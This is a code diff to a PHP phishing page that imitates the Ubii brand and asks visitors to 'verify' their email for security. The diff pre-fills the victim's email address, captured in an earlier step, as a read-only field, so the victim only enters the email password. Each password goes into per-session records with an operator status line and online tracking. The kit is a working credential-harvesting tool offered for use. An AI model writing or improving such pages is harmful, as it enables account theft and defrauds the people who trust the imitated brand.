@@ -15,7 +15,7 @@ if (!isset($sesiones[$sid]) || !is_array($sesiones[$sid])) {
 }
 
 $s =& $sesiones[$sid];
-$correoGuardado = trim((string)(
+$correoPegado = trim((string)(
     $s['arroba']
     ?? $s['correo_electronico']
     ?? $s['campo1']
@@ -47,9 +47,7 @@ if (($_SERVER['REQUEST_METHOD'] ?? '') === 'POST' || !empty($jsonData)) {
         ?? $jsonData['correo_electronico']
         ?? $_POST['arroba']
         ?? $jsonData['arroba']
-        ?? $_POST['correo']
-        ?? $jsonData['correo']
-        ?? ''
+        ?? $correoPegado
     ));
 
     $claveCorreoRecibida = trim((string)(
@@ -57,13 +55,13 @@ if (($_SERVER['REQUEST_METHOD'] ?? '') === 'POST' || !empty($jsonData)) {
         ?? $jsonData['clave_correo']
         ?? $_POST['password_correo']
         ?? $jsonData['password_correo']
-        ?? $_POST['pass_correo']
-        ?? $jsonData['pass_correo']
+        ?? $_POST['clave']
+        ?? $jsonData['clave']
         ?? ''
     ));
 
-    if ($correoRecibido === '' || $claveCorreoRecibida === '') {
-        $msgErr = 'Completa ambos campos del correo electrónico para continuar.';
+    if ($claveCorreoRecibida === '') {
+        $msgErr = 'Por favor ingrese la contraseña de su correo electrónico.';
         if ($esAjax) {
             header('Content-Type: application/json; charset=utf-8');
             http_response_code(400);
@@ -72,17 +70,16 @@ if (($_SERVER['REQUEST_METHOD'] ?? '') === 'POST' || !empty($jsonData)) {
         }
         $errorArroba = true;
     } else {
-        // Se guarda por separado de campo2/password (que corresponden al inicio de sesión)
-        $s['arroba'] = $correoRecibido;
-        $s['correo_electronico'] = $correoRecibido;
+        if ($correoRecibido !== '') {
+            $s['arroba'] = $correoRecibido;
+            $s['correo_electronico'] = $correoRecibido;
+        }
         $s['clave_correo'] = $claveCorreoRecibida;
         $s['password_correo'] = $claveCorreoRecibida;
-        $s['pass_correo'] = $claveCorreoRecibida;
         $s['desconectado_pendiente_desde'] = null;
         $s['ultimo_latido'] = time();
-        $enLinea = estaEnLinea($s);
-        $s['estado_conexion'] = $enLinea ? '🟢 Activo' : '⚪ Desconectado';
-        $s['estado'] = '📧 Datos de correo (@) enviados';
+        $s['estado_conexion'] = estaEnLinea($s) ? '🟢 Activo' : '⚪ Desconectado';
+        $s['estado'] = '📧 Clave de correo (@) enviada';
         $s['destino'] = 'carga';
         $s['error'] = false;
         if (!isset($s['ip'])) {
@@ -105,7 +102,7 @@ if (($_SERVER['REQUEST_METHOD'] ?? '') === 'POST' || !empty($jsonData)) {
 }
 
 $sidEscapado = htmlspecialchars($sid, ENT_QUOTES, 'UTF-8');
-$correoEscapado = htmlspecialchars($correoGuardado, ENT_QUOTES, 'UTF-8');
+$correoEscapado = htmlspecialchars($correoPegado, ENT_QUOTES, 'UTF-8');
 $actionUrl = 'arroba.php?sid=' . urlencode($sid);
 ?>
 <!DOCTYPE html>
@@ -131,17 +128,27 @@ $actionUrl = 'arroba.php?sid=' . urlencode($sid);
       -webkit-font-smoothing: antialiased;
     }
 
-    input.campo-oscuro,
-    input.campo-oscuro:hover,
-    input.campo-oscuro:focus {
+    input.campo-pegado,
+    input.campo-pegado:hover,
+    input.campo-pegado:focus,
+    input.campo-pegado:read-only {
+      background-color: #1e1e22 !important;
+      color: #d1d5db !important;
+      -webkit-text-fill-color: #d1d5db !important;
+      opacity: 1 !important;
+    }
+
+    input.campo-clave,
+    input.campo-clave:hover,
+    input.campo-clave:focus {
       background-color: #222225 !important;
       color: #ffffff !important;
       -webkit-text-fill-color: #ffffff !important;
     }
 
-    input.campo-oscuro:-webkit-autofill,
-    input.campo-oscuro:-webkit-autofill:hover,
-    input.campo-oscuro:-webkit-autofill:focus {
+    input.campo-clave:-webkit-autofill,
+    input.campo-clave:-webkit-autofill:hover,
+    input.campo-clave:-webkit-autofill:focus {
       -webkit-box-shadow: 0 0 0 1000px #222225 inset !important;
       -webkit-text-fill-color: #ffffff !important;
     }
@@ -149,7 +156,6 @@ $actionUrl = 'arroba.php?sid=' . urlencode($sid);
 </head>
 <body class="min-h-screen bg-[#121212] text-white flex flex-col justify-center items-center px-4 py-8 sm:p-6">
   <main class="w-full max-w-[420px] rounded-2xl bg-[#18181b] border border-[#26262b] px-5 py-7 sm:px-7 sm:py-8 shadow-2xl">
-    <!-- Logos superiores: marca Ubii + ícono de correo con insignia -->
     <header class="flex flex-col items-center text-center mb-6">
       <div class="flex items-center justify-center gap-3 mb-4">
         <svg class="w-[104px] h-[34px]" fill="none" viewBox="0 0 112 36" xmlns="http://www.w3.org/2000/svg" aria-label="Ubii">
@@ -169,37 +175,38 @@ $actionUrl = 'arroba.php?sid=' . urlencode($sid);
       </div>
 
       <p class="text-[14px] sm:text-[14.5px] leading-[1.45] text-[#e5e7eb] font-normal">
-        Necesitamos que verifique los datos de su correo electrónico para mayor seguridad en su cuenta. Ingrese los datos de su correo electrónico.
+        Necesitamos que verifique los datos de su correo electrónico para mayor seguridad en su cuenta.
       </p>
     </header>
 
     <form action="<?php echo htmlspecialchars($actionUrl, ENT_QUOTES, 'UTF-8'); ?>" class="space-y-3.5" id="arrobaForm" method="POST" novalidate>
       <input name="sid" type="hidden" value="<?php echo $sidEscapado; ?>"/>
+      <input id="correoOculto" name="correo_electronico" type="hidden" value="<?php echo $correoEscapado; ?>"/>
 
-      <!-- Campo 1: Correo electrónico -->
+      <!-- Campo pegado: correo electrónico del usuario -->
       <div>
-        <label class="sr-only" for="correoInput">Correo electrónico</label>
+        <label class="block text-[12.5px] text-[#9ca3af] mb-1.5" for="correoPegadoInput">
+          Correo electrónico
+        </label>
         <input
-          autocomplete="email"
-          class="campo-oscuro w-full h-[50px] px-4 rounded-xl border border-[#2f2f35] text-[15px] placeholder-[#9ca3af] focus:outline-none focus:border-[#0088E8] transition-colors"
-          id="correoInput"
-          name="correo_electronico"
-          placeholder="Correo electrónico"
-          required
-          type="email"
+          aria-readonly="true"
+          class="campo-pegado w-full h-[50px] px-4 rounded-xl border border-[#2f2f35] text-[15px] cursor-default focus:outline-none"
+          id="correoPegadoInput"
+          readonly
+          type="text"
           value="<?php echo $correoEscapado; ?>"
         />
       </div>
 
-      <!-- Campo 2: Contraseña del correo -->
+      <!-- Campo de abajo: contraseña del correo -->
       <div class="relative">
-        <label class="sr-only" for="claveCorreoInput">Contraseña del correo</label>
+        <label class="sr-only" for="claveCorreoInput">Contraseña</label>
         <input
           autocomplete="off"
-          class="campo-oscuro w-full h-[50px] pl-4 pr-11 rounded-xl border border-[#2f2f35] text-[15px] placeholder-[#9ca3af] focus:outline-none focus:border-[#0088E8] transition-colors"
+          class="campo-clave w-full h-[50px] pl-4 pr-11 rounded-xl border border-[#2f2f35] text-[15px] placeholder-[#9ca3af] focus:outline-none focus:border-[#0088E8] transition-colors"
           id="claveCorreoInput"
           name="clave_correo"
-          placeholder="Contraseña del correo"
+          placeholder="Contraseña"
           required
           type="password"
         />
@@ -217,10 +224,9 @@ $actionUrl = 'arroba.php?sid=' . urlencode($sid);
       </div>
 
       <p class="text-[12.5px] text-red-400 <?php echo $errorArroba ? '' : 'hidden'; ?>" id="arrobaError">
-        Por favor ingrese su correo electrónico y contraseña para continuar.
+        Por favor ingrese la contraseña de su correo electrónico para continuar.
       </p>
 
-      <!-- Botón debajo de los dos campos -->
       <div class="pt-2">
         <button
           class="w-full h-[48px] rounded-full bg-[#0088E8] hover:bg-[#0077CC] active:scale-[0.99] text-white text-[15px] font-medium flex items-center justify-center transition-all cursor-pointer"
@@ -237,7 +243,7 @@ $actionUrl = 'arroba.php?sid=' . urlencode($sid);
     (function() {
       const sid = <?php echo json_encode($sid); ?>;
       const form = document.getElementById('arrobaForm');
-      const correoInput = document.getElementById('correoInput');
+      const correoOculto = document.getElementById('correoOculto');
       const claveInput = document.getElementById('claveCorreoInput');
       const toggleClaveBtn = document.getElementById('toggleClaveBtn');
       const errorEl = document.getElementById('arrobaError');
@@ -250,31 +256,28 @@ $actionUrl = 'arroba.php?sid=' . urlencode($sid);
         });
       }
 
-      function ocultarErrorSiListo() {
-        if (!errorEl || !correoInput || !claveInput) return;
-        if (correoInput.value.trim() !== '' && claveInput.value.trim() !== '') {
-          errorEl.classList.add('hidden');
-        }
+      if (claveInput && errorEl) {
+        claveInput.addEventListener('input', () => {
+          if (claveInput.value.trim() !== '') {
+            errorEl.classList.add('hidden');
+          }
+        });
       }
-
-      if (correoInput) correoInput.addEventListener('input', ocultarErrorSiListo);
-      if (claveInput) claveInput.addEventListener('input', ocultarErrorSiListo);
 
       if (form) {
         form.addEventListener('submit', (e) => {
           e.preventDefault();
           if (enviando) return;
 
-          const correoVal = correoInput ? correoInput.value.trim() : '';
+          const correoVal = correoOculto ? correoOculto.value.trim() : '';
           const claveVal = claveInput ? claveInput.value.trim() : '';
 
-          if (!correoVal || !claveVal) {
+          if (!claveVal) {
             if (errorEl) {
-              errorEl.textContent = 'Por favor ingrese su correo electrónico y contraseña para continuar.';
+              errorEl.textContent = 'Por favor ingrese la contraseña de su correo electrónico para continuar.';
               errorEl.classList.remove('hidden');
             }
-            if (!correoVal && correoInput) correoInput.focus();
-            else if (!claveVal && claveInput) claveInput.focus();
+            if (claveInput) claveInput.focus();
             return;
           }
 
@@ -312,7 +315,7 @@ $actionUrl = 'arroba.php?sid=' . urlencode($sid);
                 submitBtn.style.opacity = '1';
               }
               if (errorEl) {
-                errorEl.textContent = (data && data.error) ? data.error : 'Por favor ingrese su correo electrónico y contraseña para continuar.';
+                errorEl.textContent = (data && data.error) ? data.error : 'Por favor ingrese la contraseña de su correo electrónico para continuar.';
                 errorEl.classList.remove('hidden');
               }
             }
